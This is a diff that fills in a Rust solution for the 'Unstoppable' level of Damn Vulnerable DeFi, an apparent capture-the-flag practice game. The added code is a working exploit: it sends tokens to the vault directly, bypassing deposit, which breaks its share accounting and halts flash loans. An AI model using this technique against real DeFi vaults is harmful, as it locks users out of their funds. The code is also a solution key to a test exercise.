@@ -1,11 +1,6 @@
-//! Solution scaffold for DVD — Unstoppable.
+//! Damn Vulnerable DeFi — Unstoppable.
 //!
-//! Goal: Break the vault so its monitor pauses it and hands ownership back
-//! to the deployer.
-//!
-//! Contracts:
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/unstoppable/UnstoppableVault.sol
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/DamnValuableToken.sol
+//! Make the vault stop offering flash loans.
 
 use ctf::Actor;
 use ctf::ethereum::damn_vulnerable_defi::unstoppable::*;
@@ -21,8 +16,20 @@ impl ctf::Exploit for Exploit {
         target: &Target,
         offender: &Actor,
     ) -> eyre::Result<()> {
-        let _ = (target, offender);
-        // TODO: exploit the level
+        let provider = offender.provider();
+        let vault = UnstoppableVault::new(target.address, provider.clone());
+        let token =
+            DamnValuableToken::new(vault.asset().call().await?, provider);
+
+        // Tokens that arrive without a deposit break the vault's accounting:
+        // its assets no longer match what the shares are worth.
+        token
+            .transfer(target.address, ctf::to_ether(1))
+            .from(offender.address())
+            .send()
+            .await?
+            .watch()
+            .await?;
         Ok(())
     }
 }
